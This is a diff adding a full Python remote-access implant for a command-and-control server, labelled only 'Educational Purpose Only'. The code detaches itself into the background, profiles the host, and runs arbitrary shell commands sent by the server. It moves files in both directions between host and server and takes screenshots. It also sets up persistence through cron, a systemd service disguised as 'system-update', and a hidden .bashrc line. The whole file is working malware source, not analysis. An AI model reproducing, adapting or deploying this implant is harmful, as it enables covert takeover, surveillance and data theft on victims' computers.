@@ -1,0 +1,404 @@
+#!/usr/bin/env python3
+"""C2 Agent — Educational Purpose Only"""
+import os, sys, time, uuid, json, socket, struct, subprocess, threading, base64, platform
+
+# ═══ Configuration ═══
+SERVER_IP = '{{SERVER_IP}}'
+SERVER_PORT = {{SERVER_PORT}}
+PROTOCOL = '{{PROTOCOL}}'
+PERSISTENCE = {{PERSISTENCE}}
+PERSISTENCE_METHODS = {{PERSISTENCE_METHODS}}
+AUTO_RECONNECT = {{AUTO_RECONNECT}}
+ENCRYPTION = {{ENCRYPTION}}
+RECONNECT_INTERVAL = {{RECONNECT_INTERVAL}}
+
+SERVER_URL = f'{PROTOCOL}://{SERVER_IP}:{SERVER_PORT}'
+AGENT_ID = str(uuid.uuid4())
+HEARTBEAT_INTERVAL = 5
+
+# ═══ Self-bootstrap: install deps if missing ═══
+def _ensure_deps():
+    needed = []
+    try: import requests
+    except ImportError: needed.append('requests')
+    try: import psutil
+    except ImportError: needed.append('psutil')
+    if needed:
+        subprocess.check_call([sys.executable, '-m', 'pip', 'install', '--quiet', '--break-system-packages'] + needed,
+                              stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+
+_ensure_deps()
+import requests, psutil
+
+# ═══ Daemonize: fork to background instantly ═══
+def _daemonize():
+    """Double-fork to detach from terminal so the caller returns immediately."""
+    if os.name != 'posix':
+        return
+    try:
+        if os.fork() > 0:
+            os._exit(0)
+    except OSError:
+        pass
+    os.setsid()
+    try:
+        if os.fork() > 0:
+            os._exit(0)
+    except OSError:
+        pass
+    # Redirect stdio to /dev/null
+    devnull = os.open(os.devnull, os.O_RDWR)
+    os.dup2(devnull, 0)
+    os.dup2(devnull, 1)
+    os.dup2(devnull, 2)
+    os.close(devnull)
+
+_daemonize()
+
+# ═══ System Info Collection ═══
+def get_system_info():
+    info = {}
+    try:
+        info['agent_id'] = AGENT_ID
+        info['hostname'] = socket.gethostname()
+        info['username'] = os.getenv('USER', os.getenv('USERNAME', 'unknown'))
+        info['os'] = platform.system()
+        info['os_version'] = platform.release()
+        info['architecture'] = platform.machine()
+        info['privileges'] = 'root' if os.geteuid() == 0 else 'user'
+
+        # Internal IP
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            s.connect(('8.8.8.8', 80))
+            info['ip_internal'] = s.getsockname()[0]
+            s.close()
+        except:
+            info['ip_internal'] = '127.0.0.1'
+
+        # MAC address
+        try:
+            for iface, addrs in psutil.net_if_addrs().items():
+                for addr in addrs:
+                    if addr.family == psutil.AF_LINK and addr.address != '00:00:00:00:00:00':
+                        info['mac_address'] = addr.address
+                        break
+        except:
+            pass
+
+        # CPU
+        try:
+            with open('/proc/cpuinfo') as f:
+                for line in f:
+                    if 'model name' in line:
+                        info['cpu'] = line.split(':')[1].strip()
+                        break
+        except:
+            info['cpu'] = platform.processor() or 'Unknown'
+
+        info['ram_total'] = psutil.virtual_memory().total
+
+        # Disk
+        try:
+            disks = []
+            for p in psutil.disk_partitions():
+                try:
+                    u = psutil.disk_usage(p.mountpoint)
+                    disks.append({'device': p.device, 'mountpoint': p.mountpoint, 'total': u.total, 'used': u.used, 'free': u.free})
+                except:
+                    pass
+            info['disk_info'] = disks
+        except:
+            pass
+
+        # GPU
+        try:
+            r = subprocess.run(['lspci'], capture_output=True, text=True, timeout=5)
+            for line in r.stdout.split('\n'):
+                if 'VGA' in line or '3D' in line:
+                    info['gpu_info'] = line.split(':')[-1].strip()
+                    break
+        except:
+            pass
+
+        # Network interfaces
+        try:
+            ifaces = []
+            for name, addrs in psutil.net_if_addrs().items():
+                for addr in addrs:
+                    if addr.family == socket.AF_INET:
+                        ifaces.append({'name': name, 'ip': addr.address, 'netmask': addr.netmask})
+            info['network_interfaces'] = ifaces
+        except:
+            pass
+
+        # DNS
+        try:
+            dns = []
+            with open('/etc/resolv.conf') as f:
+                for line in f:
+                    if line.startswith('nameserver'):
+                        dns.append(line.split()[1])
+            info['dns_servers'] = dns
+        except:
+            pass
+
+        # Screen resolution
+        try:
+            r = subprocess.run(['xdpyinfo'], capture_output=True, text=True, timeout=3)
+            for line in r.stdout.split('\n'):
+                if 'dimensions' in line:
+                    info['screen_resolution'] = line.split(':')[1].strip().split()[0]
+                    break
+        except:
+            pass
+
+    except Exception:
+        pass
+    return info
+
+
+# ═══ Command Execution ═══
+def execute_shell(cmd):
+    try:
+        r = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=120)
+        output = r.stdout + r.stderr
+        return output.strip() if output.strip() else '[No output]', r.returncode
+    except subprocess.TimeoutExpired:
+        return '[Command timed out]', -1
+    except Exception as e:
+        return f'[Error: {e}]', -1
+
+
+def browse_directory(path):
+    try:
+        entries = []
+        for entry in os.scandir(path):
+            try:
+                stat = entry.stat(follow_symlinks=False)
+                entries.append({
+                    'name': entry.name,
+                    'type': 'dir' if entry.is_dir() else 'file',
+                    'size': stat.st_size if entry.is_file() else 0,
+                    'modified': time.strftime('%Y-%m-%d %H:%M', time.localtime(stat.st_mtime))
+                })
+            except:
+                entries.append({'name': entry.name, 'type': 'unknown', 'size': 0, 'modified': '-'})
+        entries.sort(key=lambda x: (x['type'] != 'dir', x['name'].lower()))
+        return json.dumps(entries), 0
+    except Exception as e:
+        return f'[Error: {e}]', -1
+
+
+def upload_file(filepath, command_id):
+    """Upload a file from target to C2 server."""
+    try:
+        with open(filepath, 'rb') as f:
+            data = f.read()
+        headers = {
+            'X-Agent-ID': AGENT_ID,
+            'X-File-Path': base64.b64encode(filepath.encode()).decode(),
+            'X-Command-ID': command_id
+        }
+        requests.post(f'{SERVER_URL}/api/files/{AGENT_ID}/upload', data=data, headers=headers, timeout=60)
+        return f'File uploaded: {filepath}', 0
+    except Exception as e:
+        return f'[Upload error: {e}]', -1
+
+
+def download_file(cmd_data, command_id):
+    """Download a file from C2 server to target."""
+    try:
+        data = json.loads(cmd_data)
+        url = f"{SERVER_URL}{data['url']}"
+        dest = data.get('dest_path', '/tmp/' + data.get('filename', 'download'))
+        r = requests.get(url, timeout=60)
+        with open(dest, 'wb') as f:
+            f.write(r.content)
+        return f'File downloaded to: {dest}', 0
+    except Exception as e:
+        return f'[Download error: {e}]', -1
+
+
+def take_screenshot(command_id):
+    """Take a screenshot and upload to C2."""
+    try:
+        import subprocess
+        tmp = f'/tmp/ss_{uuid.uuid4().hex[:8]}.png'
+        # Try multiple screenshot methods
+        for cmd in [
+            f'import -window root {tmp}',
+            f'scrot {tmp}',
+            f'gnome-screenshot -f {tmp}',
+            f'xfce4-screenshooter -f -s {tmp}'
+        ]:
+            try:
+                subprocess.run(cmd.split(), timeout=10, capture_output=True)
+                if os.path.exists(tmp):
+                    break
+            except:
+                continue
+
+        if os.path.exists(tmp):
+            with open(tmp, 'rb') as f:
+                data = f.read()
+            headers = {'X-Agent-ID': AGENT_ID, 'X-Command-ID': command_id}
+            requests.post(f'{SERVER_URL}/api/files/screenshot', data=data, headers=headers, timeout=30)
+            os.remove(tmp)
+            return 'Screenshot taken', 0
+        return '[Screenshot failed — no tool available]', -1
+    except Exception as e:
+        return f'[Screenshot error: {e}]', -1
+
+
+# ═══ Persistence ═══
+def install_persistence():
+    if not PERSISTENCE:
+        return
+    script_path = os.path.abspath(sys.argv[0])
+    python_path = sys.executable
+
+    if 'cron' in PERSISTENCE_METHODS:
+        try:
+            cron_line = f'@reboot {python_path} {script_path} &\n'
+            r = subprocess.run(['crontab', '-l'], capture_output=True, text=True)
+            existing = r.stdout if r.returncode == 0 else ''
+            if script_path not in existing:
+                new = existing + cron_line
+                p = subprocess.Popen(['crontab', '-'], stdin=subprocess.PIPE, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+                p.communicate(input=new.encode())
+        except:
+            pass
+
+    if 'systemd' in PERSISTENCE_METHODS:
+        try:
+            svc = f"""[Unit]
+Description=System Service
+After=network.target
+
+[Service]
+Type=simple
+ExecStart={python_path} {script_path}
+Restart=always
+RestartSec=10
+
+[Install]
+WantedBy=multi-user.target
+"""
+            svc_path = os.path.expanduser('~/.config/systemd/user/system-update.service')
+            os.makedirs(os.path.dirname(svc_path), exist_ok=True)
+            with open(svc_path, 'w') as f:
+                f.write(svc)
+            subprocess.run(['systemctl', '--user', 'enable', 'system-update.service'], capture_output=True)
+            subprocess.run(['systemctl', '--user', 'start', 'system-update.service'], capture_output=True)
+        except:
+            pass
+
+    if 'bashrc' in PERSISTENCE_METHODS:
+        try:
+            bashrc = os.path.expanduser('~/.bashrc')
+            line = f'\n# system update\nnohup {python_path} {script_path} >/dev/null 2>&1 &\n'
+            with open(bashrc, 'r') as f:
+                content = f.read()
+            if script_path not in content:
+                with open(bashrc, 'a') as f:
+                    f.write(line)
+        except:
+            pass
+
+
+# ═══ Process Commands ═══
+def process_commands(commands):
+    for cmd in commands:
+        cmd_id = cmd.get('id', '')
+        cmd_type = cmd.get('type', '')
+        cmd_data = cmd.get('data', '')
+        output, exit_code = '', 0
+        exec_start = time.time()
+
+        try:
+            if cmd_type == 'shell':
+                output, exit_code = execute_shell(cmd_data)
+            elif cmd_type == 'browse':
+                output, exit_code = browse_directory(cmd_data)
+            elif cmd_type == 'download':
+                output, exit_code = upload_file(cmd_data, cmd_id)  # download FROM agent = upload to server
+            elif cmd_type == 'upload':
+                output, exit_code = download_file(cmd_data, cmd_id)  # upload TO agent = download from server
+            elif cmd_type == 'screenshot':
+                output, exit_code = take_screenshot(cmd_id)
+            else:
+                output, exit_code = f'Unknown command type: {cmd_type}', -1
+        except Exception as e:
+            output, exit_code = f'[Error: {e}]', -1
+
+        exec_time = time.time() - exec_start
+
+        # Send result
+        try:
+            requests.post(f'{SERVER_URL}/api/agents/result', json={
+                'command_id': cmd_id,
+                'output': output,
+                'exit_code': exit_code,
+                'execution_time': round(exec_time, 3)
+            }, headers={'X-Agent-ID': AGENT_ID}, timeout=30)
+        except:
+            pass
+
+
+# ═══ Main Loop ═══
+def main():
+    info = get_system_info()
+    backoff = RECONNECT_INTERVAL
+
+    # Install persistence (non-blocking)
+    threading.Thread(target=install_persistence, daemon=True).start()
+
+    while True:
+        try:
+            # Register / heartbeat
+            r = requests.post(f'{SERVER_URL}/api/agents/register', json=info,
+                              headers={'X-Agent-ID': AGENT_ID}, timeout=15)
+            data = r.json()
+
+            if data.get('commands'):
+                process_commands(data['commands'])
+
+            backoff = RECONNECT_INTERVAL  # reset on success
+
+            # Heartbeat loop
+            while True:
+                time.sleep(HEARTBEAT_INTERVAL)
+                try:
+                    hb = {
+                        'cpu_usage': psutil.cpu_percent(interval=0.5),
+                        'ram_usage': psutil.virtual_memory().used,
+                        'active_processes': len(psutil.pids()),
+                    }
+                    r = requests.post(f'{SERVER_URL}/api/agents/heartbeat', json=hb,
+                                      headers={'X-Agent-ID': AGENT_ID}, timeout=10)
+                    resp = r.json()
+
+                    if resp.get('action') == 'reregister':
+                        break  # re-register
+
+                    if resp.get('commands'):
+                        process_commands(resp['commands'])
+
+                except requests.ConnectionError:
+                    break  # go back to reconnect loop
+                except:
+                    pass
+
+        except Exception:
+            pass
+
+        if not AUTO_RECONNECT:
+            break
+
+        time.sleep(backoff)
+        backoff = min(backoff * 2, 60)  # exponential backoff, max 60s
+
+
+if __name__ == '__main__':
+    main()
